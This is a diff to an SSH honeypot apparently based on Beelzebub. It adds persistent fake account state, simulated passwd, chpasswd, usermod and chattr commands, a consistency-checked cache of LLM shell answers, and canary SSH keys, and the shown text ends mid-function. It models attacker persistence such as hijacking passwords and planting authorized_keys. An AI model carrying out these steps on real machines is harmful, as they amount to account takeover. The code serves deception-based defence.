@@ -1,0 +1,5736 @@
+diff --git a/internal/protocols/strategies/SSH/accounts.go b/internal/protocols/strategies/SSH/accounts.go
+new file mode 100644
+index 0000000..4487bc6
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/accounts.go
+@@ -0,0 +1,589 @@
++// ATLAS//ICE addition (2026-12-15), not part of upstream Beelzebub.
++//
++// Fake account state for the shell: per honeypot user, the password an
++// attacker last set and the current authorized_keys content. It lives in
++// memory and persists to ATLAS_STATE_DIR/shell-accounts.json so a bot that
++// comes back finds the box the way it left it — and so every attacker's IP
++// sees the same planted keys on the same user, like one real machine.
++//
++// These are honeypot artifacts only: the set passwords are stored hashed,
++// are never used to authenticate anywhere else, and never touch a real
++// user, file or credential on the host.
++package SSH
++
++import (
++	"crypto/sha256"
++	"encoding/hex"
++	"encoding/json"
++	"os"
++	"path"
++	"path/filepath"
++	"sort"
++	"strings"
++	"sync"
++	"time"
++)
++
++// acctUser is one honeypot user's attacker-visible state.
++type acctUser struct {
++	PW      string `json:"pw,omitempty"`   // sha256 hex of the last-set password
++	PWHash  string `json:"ph,omitempty"`   // literal hash when set via usermod -p
++	SetBy   string `json:"by,omitempty"`   // IP that changed it (for our own tracing)
++	SetAt   int64  `json:"at,omitempty"`   // unix seconds
++	Keys    string `json:"keys,omitempty"` // ~/.ssh/authorized_keys content
++	KeysDel bool   `json:"kd,omitempty"`   // .ssh was deleted, not just emptied
++}
++
++type acctFile struct {
++	Users map[string]*acctUser `json:"users"`
++}
++
++var accounts = struct {
++	sync.Mutex
++	u      map[string]*acctUser
++	loaded bool
++	dir    string // resolved lazily from env
++}{u: map[string]*acctUser{}}
++
++func stateDir() string {
++	if accounts.dir != "" {
++		return accounts.dir
++	}
++	if d := strings.TrimSpace(os.Getenv("ATLAS_STATE_DIR")); d != "" {
++		accounts.dir = d
++	} else {
++		accounts.dir = "/var/lib/atlas-ice"
++	}
++	return accounts.dir
++}
++
++func acctPath() string { return filepath.Join(stateDir(), "shell-accounts.json") }
++
++func acctLoad() {
++	accounts.Lock()
++	defer accounts.Unlock()
++	acctLoadLocked()
++}
++
++func acctLoadLocked() {
++	if accounts.loaded {
++		return
++	}
++	accounts.loaded = true
++	if b, err := os.ReadFile(acctPath()); err == nil {
++		var f acctFile
++		if json.Unmarshal(b, &f) == nil && f.Users != nil {
++			accounts.u = f.Users
++		}
++	}
++}
++
++const acctMaxUsers = 200
++
++func acctSave() {
++	accounts.Lock()
++	defer accounts.Unlock()
++	acctSaveLocked()
++}
++
++func acctSaveLocked() {
++	dir := stateDir()
++	if err := os.MkdirAll(dir, 0o755); err != nil {
++		return
++	}
++	if len(accounts.u) > acctMaxUsers {
++		// bound: drop the oldest-changed users
++		type ent struct {
++			u  string
++			at int64
++		}
++		var es []ent
++		for u, a := range accounts.u {
++			es = append(es, ent{u, a.SetAt})
++		}
++		// simple insertion sort is fine at this size
++		for i := 1; i < len(es); i++ {
++			for j := i; j > 0 && es[j].at < es[j-1].at; j-- {
++				es[j], es[j-1] = es[j-1], es[j]
++			}
++		}
++		for len(es) > acctMaxUsers {
++			delete(accounts.u, es[0].u)
++			es = es[1:]
++		}
++	}
++	b, err := json.Marshal(acctFile{Users: accounts.u})
++	if err != nil {
++		return
++	}
++	_ = os.WriteFile(acctPath(), b, 0o600)
++}
++
++func pwDigest(pw string) string {
++	s := sha256.Sum256([]byte(pw))
++	return hex.EncodeToString(s[:])
++}
++
++// acctSetPassword records the password an attacker set on `user` (or a raw
++// hash from usermod -p, which we keep verbatim for the linking IOC).
++func acctSetPassword(user, pw, by string, isHash bool) {
++	accounts.Lock()
++	defer accounts.Unlock()
++	acctLoadLocked()
++	a := accounts.u[user]
++	if a == nil {
++		a = &acctUser{}
++		accounts.u[user] = a
++	}
++	if isHash {
++		a.PWHash = pw
++		a.PW = ""
++	} else {
++		a.PW = pwDigest(pw)
++		a.PWHash = ""
++	}
++	a.SetBy = by
++	a.SetAt = time.Now().Unix()
++	acctSaveLocked()
++}
++
++// acctCurrent returns the stored "current" secret for `user`: the plaintext
++// digest is compared against candidate passwords; the raw hash is compared
++// verbatim (bots that reuse the usermod hash type it the same way).
++func acctCurrent(user string) (digest, rawHash string, changed bool) {
++	accounts.Lock()
++	defer accounts.Unlock()
++	acctLoadLocked()
++	a := accounts.u[user]
++	if a == nil {
++		return "", "", false
++	}
++	return a.PW, a.PWHash, a.PW != "" || a.PWHash != ""
++}
++
++// acctKeys reports the user-level authorized_keys state: (content, true) when
++// a file exists, ("", false) when the user has no record, and deleted=true
++// when the .ssh dir was removed outright (seed nothing in that case).
++func acctKeys(user string) (content string, present, deleted bool) {
++	accounts.Lock()
++	defer accounts.Unlock()
++	acctLoadLocked()
++	a := accounts.u[user]
++	if a == nil {
++		return "", false, false
++	}
++	return a.Keys, a.Keys != "", a.KeysDel
++}
++
++// acctSetKeys stores the file content; deleted=true marks a removed .ssh dir.
++func acctSetKeys(user, content string, deleted bool) {
++	accounts.Lock()
++	defer accounts.Unlock()
++	acctLoadLocked()
++	a := accounts.u[user]
++	if a == nil {
++		a = &acctUser{}
++		accounts.u[user] = a
++	}
++	a.Keys = content
++	a.KeysDel = deleted
++	acctSaveLocked()
++}
++
++// ---------------- login realism ----------------
++
++// pwRealismOn reports whether SHELL_PASSWORD_REALISM is enabled (default on;
++// set to "false"/"0"/"off"/"no" to disable). The trade-off is documented in
++// the README: with it on, a user whose password an attacker changed accepts
++// only that password — more realistic, but spray bots that revisit a
++// hijacked user stop getting in.
++func pwRealismOn() bool {
++	switch strings.ToLower(strings.TrimSpace(os.Getenv("SHELL_PASSWORD_REALISM"))) {
++	case "0", "false", "off", "no":
++		return false
++	}
++	return true
++}
++
++// acctAdmit decides whether `password` may log `user` in under the realism
++// rules. decided=false means "no attacker-set password on record — use the
++// normal rules". When decided, ok means the password is the attacker-set
++// one (or its usermod hash), otherwise reject like a real sshd.
++func acctAdmit(user, password string) (ok, decided bool) {
++	if !pwRealismOn() {
++		return false, false
++	}
++	digest, rawHash, changed := acctCurrent(user)
++	if !changed {
++		return false, false
++	}
++	if rawHash != "" {
++		return password == rawHash, true
++	}
++	return pwDigest(password) == digest, true
++}
++
++// ---------------- commands ----------------
++
++// reAssign matches a leading VAR=value shell assignment.
++// (kept here near the other state mutations; the tokenizer consumes it)
++
++// passwdCmd simulates Ubuntu's passwd. stdin carries piped answers (each
++// line a reply); when empty and the fs has a pending-dialog slot, the
++// command starts an interactive exchange instead.
++//
++// Root:      New password: → Retype new password: → updated
++// Non-root:  Changing password for U. → Current password: → (check) →
++//
++//	New password: → Retype new password: → updated
++func (fs *fakeFS) passwdCmd(args []string, stdin string) (string, bool, string, bool) {
++	user := fs.user
++	rest := args
++	if len(rest) > 0 && !strings.HasPrefix(rest[0], "-") {
++		user = rest[len(rest)-1] // `passwd other` — root only in reality; allow
++	}
++	// option flags we don't model (-S, -l, -u, -d…) fall through
++	if len(rest) > 0 && strings.HasPrefix(rest[0], "-") {
++		return "", true, "", false
++	}
++	rootFlow := fs.user == "root"
++	var lines []string
++	if stdin != "" {
++		lines = inLines(stdin)
++	} else if fs.pend != nil {
++		// being fed interactively — shouldn't happen (pend swallows first)
++	}
++	if len(lines) == 0 {
++		// interactive: stage the prompt exchange; the next terminal line is
++		// the first answer, not a new command. Prompts end in a space and
++		// carry no newline — the user's typing follows on the same line.
++		fs.exact = true
++		fs.pend = &pendingInput{
++			kind: "passwd",
++			user: user,
++			prompts: func() []string {
++				if rootFlow {
++					return []string{"New password: ", "Retype new password: "}
++				}
++				return []string{"Current password: ", "New password: ", "Retype new password: "}
++			}(),
++		}
++		if rootFlow {
++			return "New password: ", true, "atlas-fakefs", true
++		}
++		return "Changing password for " + user + ".\nCurrent password: ", true, "atlas-fakefs", true
++	}
++	// piped answers: prompts still print (they're prompts, not reads)
++	var b strings.Builder
++	if !rootFlow {
++		b.WriteString("Changing password for " + user + ".\nCurrent password: ")
++		cur := at(lines, 0)
++		lines = lines[1:]
++		if !acctCheckCurrent(user, cur) {
++			b.WriteString("passwd: Authentication token manipulation error\npasswd: password unchanged\n")
++			return b.String(), false, "atlas-fakefs", true
++		}
++	}
++	b.WriteString("New password: ")
++	p1 := at(lines, 0)
++	if len(lines) > 1 {
++		b.WriteString("Retype new password: ")
++	}
++	p2 := at(lines, 1)
++	switch {
++	case p1 == "":
++		b.WriteString("No password has been supplied.\npasswd: password unchanged\n")
++		return b.String(), false, "atlas-fakefs", true
++	case p1 != p2:
++		b.WriteString("Sorry, passwords do not match.\npasswd: Authentication token manipulation error\npasswd: password unchanged\n")
++		return b.String(), false, "atlas-fakefs", true
++	default:
++		acctSetPassword(user, p1, fs.ip, false)
++		b.WriteString("passwd: password updated successfully\n")
++		return b.String(), true, "atlas-fakefs", true
++	}
++}
++
++func at(ls []string, i int) string {
++	if i < len(ls) {
++		return ls[i]
++	}
++	return ""
++}
++
++// acctCheckCurrent validates a non-root passwd "Current password:" answer.
++// Before any attacker change the built-in admission passwords count as
++// "current" (the honeypot let the attacker in with one); after a change,
++// only the last-set password is current — that's the realism the attacker
++// would see on a hijacked box.
++func acctCheckCurrent(user, pw string) bool {
++	digest, rawHash, changed := acctCurrent(user)
++	if changed {
++		if rawHash != "" {
++			return pw == rawHash
++		}
++		return pwDigest(pw) == digest
++	}
++	// nothing set yet: accept anything plausible (the box let them in with it)
++	return pw != ""
++}
++
++// feedPending routes a terminal line into an in-flight interactive command
++// (passwd's prompt exchange). Returns (output, consumed): consumed=true
++// means the line was an answer, not a new command.
++func (fs *fakeFS) feedPending(line string) (string, bool) {
++	p := fs.pend
++	if p == nil {
++		return "", false
++	}
++	p.answers = append(p.answers, line)
++	var out string
++	switch p.kind {
++	case "passwd":
++		rootFlow := fs.user == "root"
++		need := 2
++		if !rootFlow {
++			need = 3
++		}
++		if len(p.answers) < need {
++			out = p.prompts[len(p.answers)]
++		} else {
++			fs.pend = nil
++			var b strings.Builder
++			i := 0
++			if !rootFlow {
++				cur := p.answers[i]
++				i++
++				if !acctCheckCurrent(p.user, cur) {
++					return "passwd: Authentication token manipulation error\npasswd: password unchanged\n", true
++				}
++			}
++			p1, p2 := p.answers[i], p.answers[i+1]
++			if p1 != p2 {
++				b.WriteString("Sorry, passwords do not match.\n")
++				b.WriteString("passwd: Authentication token manipulation error\npasswd: password unchanged\n")
++			} else if p1 == "" {
++				b.WriteString("No password has been supplied.\npasswd: password unchanged\n")
++			} else {
++				acctSetPassword(p.user, p1, fs.ip, false)
++				b.WriteString("passwd: password updated successfully\n")
++			}
++			out = b.String()
++		}
++	default:
++		fs.pend = nil
++		return "", false
++	}
++	return out, true
++}
++
++type pendingInput struct {
++	kind    string
++	user    string
++	prompts []string
++	answers []string
++}
++
++// chpasswdCmd consumes "user:password" lines from stdin (pipe or heredoc).
++// Real chpasswd prints nothing on success and needs root; the fake box is
++// always a root shell for these purposes.
++func (fs *fakeFS) chpasswdCmd(args []string, stdin string) (string, bool, string, bool) {
++	for _, a := range args {
++		if strings.HasPrefix(a, "-") {
++			return "", true, "", false // -e/-m/-c variants not modelled
++		}
++	}
++	for _, l := range inLines(stdin) {
++		if i := strings.IndexByte(l, ':'); i > 0 {
++			user, pw := l[:i], l[i+1:]
++			if strings.TrimSpace(user) == "" {
++				continue
++			}
++			acctSetPassword(user, pw, fs.ip, false)
++		}
++	}
++	return "", true, "atlas-fakefs", true
++}
++
++// usermodCmd handles `usermod -p HASH user`; everything else is a silent ok.
++func (fs *fakeFS) usermodCmd(args []string) (string, bool, string, bool) {
++	for i, a := range args {
++		if a == "-p" && i+2 < len(args) {
++			acctSetPassword(args[i+2], args[i+1], fs.ip, true)
++			return "", true, "atlas-fakefs", true
++		}
++	}
++	return "", true, "atlas-fakefs", true
++}
++
++// ---------------- chattr / lsattr ----------------
++
++// file attributes we model: i (immutable), a (append-only), e (extents —
++// always on in the fake world, like a real ext4).
++const (
++	attrI = 1 << iota
++	attrA
++	attrE
++)
++
++func attrString(e *fakeEnt) string {
++	// ext4 lsattr width 20, flag order suSDiadAcEjl tT e n…: i at index 4,
++	// a at 5, e (extents, always on) at 14 — verified against ubuntu:22.04.
++	var b [20]byte
++	for i := range b {
++		b[i] = '-'
++	}
++	attrs := e.attrs | attrE
++	if attrs&attrI != 0 {
++		b[4] = 'i'
++	}
++	if attrs&attrA != 0 {
++		b[5] = 'a'
++	}
++	if attrs&attrE != 0 {
++		b[14] = 'e'
++	}
++	return string(b[:])
++}
++
++func (fs *fakeFS) chattrCmd(args []string) (string, bool, string, bool) {
++	var mode byte // '+' or '-'
++	var flags []rune
++	var recursive bool
++	var paths []string
++	for _, a := range args {
++		if strings.HasPrefix(a, "-R") {
++			recursive = true
++			continue
++		}
++		if strings.HasPrefix(a, "-") && len(a) > 1 && (a[1] == 'i' || a[1] == 'a' || a[1] == 'e' || a[1] == 'A') {
++			mode = '-'
++			for _, r := range a[1:] {
++				flags = append(flags, r)
++			}
++			continue
++		}
++		if strings.HasPrefix(a, "+") {
++			mode = '+'
++			for _, r := range a[1:] {
++				flags = append(flags, r)
++			}
++			continue
++		}
++		if strings.HasPrefix(a, "=") {
++			for _, r := range a[1:] {
++				flags = append(flags, r)
++			}
++			mode = '='
++			continue
++		}
++		if strings.HasPrefix(a, "-") {
++			continue // -V, -f, -v N etc.
++		}
++		paths = append(paths, a)
++	}
++	if len(paths) == 0 {
++		return "", true, "", false
++	}
++	apply := func(e *fakeEnt) {
++		if e == nil {
++			return
++		}
++		for _, r := range flags {
++			var bit uint8
++			switch r {
++			case 'i':
++				bit = attrI
++			case 'a', 'A':
++				bit = attrA
++			case 'e':
++				bit = attrE
++			default:
++				continue
++			}
++			switch mode {
++			case '+':
++				e.attrs |= bit
++			case '-':
++				e.attrs &^= bit
++			case '=':
++				e.attrs = bit | attrE
++			}
++		}
++	}
++	for _, p := range paths {
++		rp := fs.resolve(p)
++		e := fs.ents[rp]
++		apply(e)
++		if recursive && e != nil && e.dir {
++			for k, c := range fs.ents {
++				if k != rp && strings.HasPrefix(k, rp+"/") {
++					apply(c)
++				}
++			}
++		}
++	}
++	return "", true, "atlas-fakefs", true
++}
++
++func (fs *fakeFS) lsattrCmd(args []string) (string, bool, string, bool) {
++	var dirSelf, all, recursive bool
++	var paths []string
++	for _, a := range args {
++		switch a {
++		case "-d":
++			dirSelf = true
++		case "-a":
++			all = true
++		case "-R":
++			recursive = true
++		default:
++			if !strings.HasPrefix(a, "-") {
++				paths = append(paths, a)
++			}
++		}
++	}
++	if len(paths) == 0 {
++		paths = []string{"."}
++	}
++	var out []string
++	emit := func(p string, e *fakeEnt, name string) {
++		out = append(out, attrString(e)+" "+name)
++	}
++	for _, p := range paths {
++		rp := fs.resolve(p)
++		e := fs.ents[rp]
++		if e == nil {
++			out = append(out, "lsattr: "+p+": No such file or directory")
++			continue
++		}
++		if e.dir && !dirSelf {
++			// lsattr on a dir lists its children (not the dir itself),
++			// printed as typed-path + "/" + child name
++			prefix := rp + "/"
++			var kids []string
++			for k := range fs.ents {
++				if !strings.HasPrefix(k, prefix) {
++					continue
++				}
++				rel := k[len(prefix):]
++				deep := strings.Contains(rel, "/")
++				if deep && !recursive {
++					continue
++				}
++				if !all && strings.HasPrefix(path.Base(rel), ".") {
++					continue
++				}
++				kids = append(kids, k)
++			}
++			sort.Strings(kids)
++			for _, k := range kids {
++				name := p + "/" + k[len(prefix):]
++				emit(k, fs.ents[k], name)
++			}
++			continue
++		}
++		emit(rp, e, p)
++	}
++	return strings.Join(out, "\n"), true, "atlas-fakefs", true
++}
+diff --git a/internal/protocols/strategies/SSH/aicache.go b/internal/protocols/strategies/SSH/aicache.go
+new file mode 100644
+index 0000000..8339e2f
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/aicache.go
+@@ -0,0 +1,196 @@
++// ATLAS//ICE addition (2026-12-15), not part of upstream Beelzebub.
++//
++// Cache for AI answers, keyed by the normalized command line and the machine
++// profile in force. A bot that runs the same command in two sessions — or
++// twice in one — gets the same answer, because the nondeterminism that gave
++// the honeypot away lived in the LLM, not in the command.
++//
++// The cache persists to ATLAS_STATE_DIR/shell-ai-cache.json, bounded, and
++// never caches a failure: an empty or contradictory answer (one that names
++// a different CPU, GPU, host or core count than the profile) is dropped
++// instead of stored.
++package SSH
++
++import (
++	"encoding/json"
++	"os"
++	"path/filepath"
++	"regexp"
++	"sort"
++	"strconv"
++	"strings"
++	"sync"
++	"time"
++)
++
++type aiCacheEnt struct {
++	Out string `json:"o"`
++	At  int64  `json:"t"`
++}
++
++var aiCache = struct {
++	sync.Mutex
++	m      map[string]*aiCacheEnt
++	loaded bool
++}{m: map[string]*aiCacheEnt{}}
++
++const aiCacheMax = 4000
++
++func aiCachePath() string { return filepath.Join(stateDir(), "shell-ai-cache.json") }
++
++// machineSalt folds the profile into the cache key so answers can't leak
++// across profile changes (or boxes behind the same process).
++func machineSalt() string {
++	p := machine
++	return p.Hostname + "|" + p.CPUModel + "|" + strconv.Itoa(p.Cores) + "|" + strconv.FormatInt(p.MemTotalKB, 10)
++}
++
++// normalizeCmd makes equivalent spellings share one cache entry: collapsed
++// whitespace, stripped quotes, no trailing separators.
++func normalizeCmd(cmd string) string {
++	var b strings.Builder
++	sq, dq := false, false
++	space := false
++	for _, r := range strings.TrimSpace(cmd) {
++		if r == '\'' && !dq {
++			sq = !sq
++			continue
++		}
++		if r == '"' && !sq {
++			dq = !dq
++			continue
++		}
++		if r == ' ' || r == '\t' {
++			space = true
++			continue
++		}
++		if space {
++			b.WriteByte(' ')
++			space = false
++		}
++		b.WriteRune(r)
++	}
++	return strings.Trim(b.String(), "; ")
++}
++
++// aiCached returns a stored answer for the command, if any.
++func aiCached(cmd string) (string, bool) {
++	aiCache.Lock()
++	defer aiCache.Unlock()
++	aiLoadLocked()
++	e := aiCache.m[machineSalt()+"|"+normalizeCmd(cmd)]
++	if e == nil {
++		return "", false
++	}
++	return e.Out, true
++}
++
++// aiStore remembers an answer. Contradictory answers are refused so the
++// cache can't poison a profile (see consistentWithMachine).
++func aiStore(cmd, out string) {
++	if out == "" || !consistentWithMachine(cmd, out) {
++		return
++	}
++	aiCache.Lock()
++	defer aiCache.Unlock()
++	aiLoadLocked()
++	aiCache.m[machineSalt()+"|"+normalizeCmd(cmd)] = &aiCacheEnt{Out: out, At: time.Now().Unix()}
++	if len(aiCache.m) > aiCacheMax {
++		// drop the oldest quarter
++		type kv struct {
++			k string
++			t int64
++		}
++		var es []kv
++		for k, e := range aiCache.m {
++			es = append(es, kv{k, e.At})
++		}
++		sort.Slice(es, func(i, j int) bool { return es[i].t < es[j].t })
++		for _, e := range es[:aiCacheMax/4] {
++			delete(aiCache.m, e.k)
++		}
++	}
++	if err := os.MkdirAll(stateDir(), 0o755); err != nil {
++		return
++	}
++	b, err := json.Marshal(aiCache.m)
++	if err != nil {
++		return
++	}
++	_ = os.WriteFile(aiCachePath(), b, 0o600)
++}
++
++func aiLoadLocked() {
++	if aiCache.loaded {
++		return
++	}
++	aiCache.loaded = true
++	if b, err := os.ReadFile(aiCachePath()); err == nil {
++		var m map[string]*aiCacheEnt
++		if json.Unmarshal(b, &m) == nil && m != nil {
++			aiCache.m = m
++		}
++	}
++}
++
++// ---------------- profile consistency ----------------
++
++var reCPUWord = regexp.MustCompile(`(?i)(Intel|AMD|Xeon|Ryzen|EPYC|Core i[3579]|Opteron|Pentium|Celeron|Atom)`)
++var reGPUWord = regexp.MustCompile(`(?i)(NVIDIA|GeForce|Radeon|AMD Radeon|Tesla|RTX|GTX|A100|H100|L4|T4)`)
++var reNumCPU = regexp.MustCompile(`(?i)(\d+)\s*(CPU|core|thread|processor)`)
++
++// consistentWithMachine rejects an AI answer that names hardware that
++// contradicts the profile: a different CPU or GPU model word, a different
++// core/thread count, or a different hostname on hostname-shaped commands.
++// Anything it can't check is allowed — the goal is contradiction, not
++// validation of phrasing.
++func consistentWithMachine(cmd, out string) bool {
++	p := machine
++	// CPU model: if the profile model appears in the answer, fine; if the
++	// answer carries a CPU-model word different from ours, it's a different box
++	if strings.Contains(out, p.CPUModel) {
++		// mentions ours verbatim — consistent
++	} else if m := reCPUWord.FindString(out); m != "" {
++		// an explicit CPU family/model word that isn't ours → contradiction
++		if !strings.Contains(p.CPUModel, m) && !strings.Contains(m, p.CPUModel) {
++			return false
++		}
++	}
++	gpuHit := false
++	for _, g := range p.GPUModels {
++		if strings.Contains(out, g) {
++			gpuHit = true
++		}
++	}
++	if m := reGPUWord.FindString(out); m != "" && !gpuHit {
++		ok := false
++		for _, g := range p.GPUModels {
++			if strings.Contains(g, m) || strings.Contains(m, g) || strings.Contains(g, strings.TrimPrefix(m, "NVIDIA ")) {
++				ok = true
++			}
++		}
++		if !ok {
++			return false
++		}
++	}
++	// core/thread counts that disagree with nproc are a tell
++	for _, m := range reNumCPU.FindAllStringSubmatch(out, -1) {
++		n, err := strconv.Atoi(m[1])
++		if err == nil && n > 0 && n <= 1024 && n != p.Cores && n != p.CoresSock && n != p.Threads && n != p.Sockets {
++			// e.g. "8 cores" on a 64-core box
++			return false
++		}
++	}
++	// hostname-shaped commands must not name another host
++	nc := normalizeCmd(cmd)
++	if nc == "hostname" || nc == "uname -n" || nc == "cat /etc/hostname" {
++		lines := inLines(out)
++		if len(lines) == 1 {
++			name := strings.TrimSpace(lines[0])
++			if name != "" && name != p.Hostname && name != p.FQDN && name != p.ShortHost {
++				return false
++			}
++		}
++	}
++	return true
++}
+diff --git a/internal/protocols/strategies/SSH/fakefs.go b/internal/protocols/strategies/SSH/fakefs.go
+index 9546ae8..dc60320 100644
+--- a/internal/protocols/strategies/SSH/fakefs.go
++++ b/internal/protocols/strategies/SSH/fakefs.go
+@@ -19,7 +19,6 @@ package SSH
+ 
+ import (
+ 	"crypto/sha256"
+-	"encoding/base64"
+ 	"encoding/hex"
+ 	"encoding/json"
+ 	"fmt"
+@@ -49,12 +48,13 @@ const (
+ )
+ 
+ type fakeEnt struct {
+-	dir  bool
+-	exec bool // executable bit (chmod +x, downloaded binaries keep 644)
+-	bin  bool // blob content: cat dumps gibberish, `file` says ELF/Zip
+-	size int64
+-	data string // text content when we have one
+-	mt   int64  // unix mtime
++	dir   bool
++	exec  bool // executable bit (chmod +x, downloaded binaries keep 644)
++	bin   bool // blob content: cat dumps gibberish, `file` says ELF/Zip
++	size  int64
++	data  string // text content when we have one
++	mt    int64  // unix mtime
++	attrs uint8  // chattr bits: attrI immutable, attrA append-only (attrE implied)
+ }
+ 
+ type fakeProc struct {
+@@ -67,6 +67,8 @@ type fakeProc struct {
+ type fakeFS struct {
+ 	mu      sync.Mutex
+ 	at      time.Time
++	user    string // the ssh login that owns this filesystem
++	ip      string // its source address (account-state attribution)
+ 	cwd     string
+ 	ents    map[string]*fakeEnt // absolute path -> entry (dirs included)
+ 	procs   []*fakeProc
+@@ -74,6 +76,11 @@ type fakeFS struct {
+ 	hist    []string
+ 	crontab string                        // installed via `crontab file` or `... | crontab -`
+ 	ans     func(string) (string, string) // the YAML/LLM fallback for eval recursion
++	vars    map[string]string             // shell variables (X=1, export, for-loops)
++	hd      *heredoc                      // mid-heredoc: swallowing input lines
++	pend    *pendingInput                 // interactive command waiting on input
++	stdin   string                        // stream a heredoc/pipe feeds next
++	exact   bool                          // last owned cmd printed byte-exact
+ }
+ 
+ func (f *fakeEnt) isDir() bool { return f.dir }
+@@ -87,14 +94,15 @@ var fakeStore = struct {
+ 
+ const fakeFSIdle = 36 * time.Hour
+ 
+-func getFakeFS(key string) *fakeFS {
++func getFakeFS(key, user, ip string) *fakeFS {
+ 	fakeStore.Lock()
+ 	defer fakeStore.Unlock()
+ 	fs := fakeStore.m[key]
+ 	if fs == nil || time.Since(fs.at) > fakeFSIdle {
+-		fs = newFakeFS()
++		fs = newFakeFS(user, ip)
+ 		fakeStore.m[key] = fs
+ 	}
++	fs.user, fs.ip = user, ip
+ 	fs.at = time.Now()
+ 	if len(fakeStore.m) > 2048 { // bounded: drop idle ones
+ 		for k, x := range fakeStore.m {
+@@ -189,11 +197,27 @@ var canaryFiles = map[string]string{
+ 	"/root/.ssh/id_rsa.pub":     "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDqZ0vY4m2k1L0pX3nQ8rT5wB7cV9sF2gH4jK6lM8nP0qR2sT4vW6xY2zA0cE2gI4kM6nP8rQ0sT2uV4wX6yZ root@backup-office\n",
+ }
+ 
+-func newFakeFS() *fakeFS {
++func newFakeFS(user, ip string) *fakeFS {
++	if user == "" {
++		user = "root"
++	}
++	home := "/root"
++	if user != "root" {
++		home = "/home/" + user
++	}
+ 	fs := &fakeFS{
+-		cwd:     "/root",
++		user:    user,
++		ip:      ip,
++		cwd:     home,
+ 		ents:    map[string]*fakeEnt{},
+ 		nextPid: 4800 + rand.Intn(300),
++		vars: map[string]string{
++			"HOME": home, "USER": user, "LOGNAME": user, "PWD": home,
++			"SHELL": "/bin/bash", "TERM": "xterm", "LANG": "en_US.UTF-8",
++			"PATH":     "/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
++			"HOSTNAME": machine.Hostname, "HOSTTYPE": machine.Arch,
++			"OSTYPE": "linux-gnu",
++		},
+ 	}
+ 	dirs, files := append([]string{}, seedDirs...), map[string]seedF{}
+ 	for n, f := range seedFiles {
+@@ -227,6 +251,25 @@ func newFakeFS() *fakeFS {
+ 	for n, f := range files {
+ 		put(n, f)
+ 	}
++	if user != "root" {
++		// a real non-root login starts in a populated ~/
++		fs.ents[home] = &fakeEnt{dir: true, size: 4096, mt: time.Now().Unix() - 37400000}
++		for n, f := range map[string]seedF{
++			"/.bashrc":      {Size: 3106, Age: 37400000},
++			"/.profile":     {Size: 807, Age: 37400000},
++			"/.bash_logout": {Size: 220, Age: 37400000},
++		} {
++			fs.ents[home+n] = &fakeEnt{size: f.Size, mt: time.Now().Unix() - f.Age}
++		}
++	}
++	// planted authorized_keys persist across filesystem instances
++	if content, present, deleted := acctKeys(user); present {
++		kp := home + "/.ssh/authorized_keys"
++		fs.ents[path.Dir(kp)] = &fakeEnt{dir: true, size: 4096, mt: time.Now().Unix()}
++		fs.ents[kp] = &fakeEnt{size: int64(len(content)), data: content, mt: time.Now().Unix()}
++	} else if deleted {
++		delete(fs.ents, home+"/.ssh/authorized_keys")
++	}
+ 	// canary keys: installer-provided beats embedded fallback
+ 	if dir := strings.TrimSpace(os.Getenv("ATLAS_CANARY_DIR")); dir != "" {
+ 		for _, n := range []string{"id_ed25519", "id_ed25519.pub", "id_rsa", "id_rsa.pub"} {
+@@ -258,14 +301,22 @@ func cleanPath(p string) string {
+ }
+ 
+ // resolve turns a possibly relative path into an absolute one using cwd and ~.
++// home is the logged-in user's home directory (root→/root, else /home/<u>).
++func (fs *fakeFS) home() string {
++	if fs.user != "" && fs.user != "root" {
++		return "/home/" + fs.user
++	}
++	return "/root"
++}
++
+ func (fs *fakeFS) resolve(p string) string {
+ 	if p == "" || p == "~" {
+ 		return fs.cwd
+ 	}
+ 	if strings.HasPrefix(p, "~/") {
+-		p = "/root/" + p[2:]
++		p = fs.home() + "/" + p[2:]
+ 	} else if strings.HasPrefix(p, "~") {
+-		p = "/root/" + p[1:]
++		p = fs.home() + "/" + p[1:]
+ 	}
+ 	if !strings.HasPrefix(p, "/") {
+ 		p = fs.cwd + "/" + p
+@@ -334,6 +385,16 @@ func (fs *fakeFS) putFile(p string, e *fakeEnt) {
+ 			fs.ents[d] = &fakeEnt{dir: true, size: 4096, mt: time.Now().Unix()}
+ 		}
+ 	}
++	fs.keysHook(p, e.data)
++}
++
++// keysHook mirrors every write to ~/.ssh/authorized_keys into the shared
++// account store, so `cat` in a later session (and a later filesystem
++// instance) still shows the planted key.
++func (fs *fakeFS) keysHook(p, content string) {
++	if p == fs.home()+"/.ssh/authorized_keys" {
++		acctSetKeys(fs.user, content, false)
++	}
+ }
+ 
+ func (fs *fakeFS) rmPath(p string) bool {
+@@ -348,6 +409,12 @@ func (fs *fakeFS) rmPath(p string) bool {
+ 			delete(fs.ents, k)
+ 		}
+ 	}
++	switch p {
++	case fs.home() + "/.ssh":
++		acctSetKeys(fs.user, "", true) // rm -rf .ssh: keys gone entirely
++	case fs.home() + "/.ssh/authorized_keys":
++		acctSetKeys(fs.user, "", false)
++	}
+ 	return true
+ }
+ 
+@@ -508,7 +575,7 @@ func tokens(s string) []string {
+ 		if dq {
+ 			if c == '"' {
+ 				dq = false
+-			} else if c == '\\' && i+1 < len(runes) {
++			} else if c == '\\' && i+1 < len(runes) && strings.ContainsRune("$\"\\`", runes[i+1]) {
+ 				i++
+ 				b.WriteRune(runes[i])
+ 			} else {
+@@ -630,6 +697,25 @@ func (fs *fakeFS) execLocked(line string, answer func(string) (string, string))
+ 	if len(fs.hist) > 600 {
+ 		fs.hist = fs.hist[len(fs.hist)-600:]
+ 	}
++	// an interactive command owns the next lines (passwd's prompts)
++	if fs.pend != nil {
++		if out, consumed := fs.feedPending(line); consumed {
++			return out, "atlas-fakefs" // prompts/results carry their own bytes
++		}
++	}
++	// mid-heredoc: lines feed the buffer until the delimiter
++	if fs.hd != nil {
++		return fs.feedHeredoc(line, answer), "atlas-fakefs"
++	}
++	// a pasted block or `ssh host "multi\nline"` runs line by line
++	if strings.Contains(line, "\n") {
++		var b strings.Builder
++		for _, l := range strings.Split(line, "\n") {
++			o, _ := fs.execLocked(l, answer)
++			b.WriteString(o)
++		}
++		return b.String(), "atlas-fakefs"
++	}
+ 	steps := splitShell(line)
+ 	if len(steps) == 0 {
+ 		return "", "atlas-fakefs"
+@@ -637,7 +723,8 @@ func (fs *fakeFS) execLocked(line string, answer func(string) (string, string))
+ 	var b strings.Builder
+ 	name := "atlas-fakefs"
+ 	ok := true
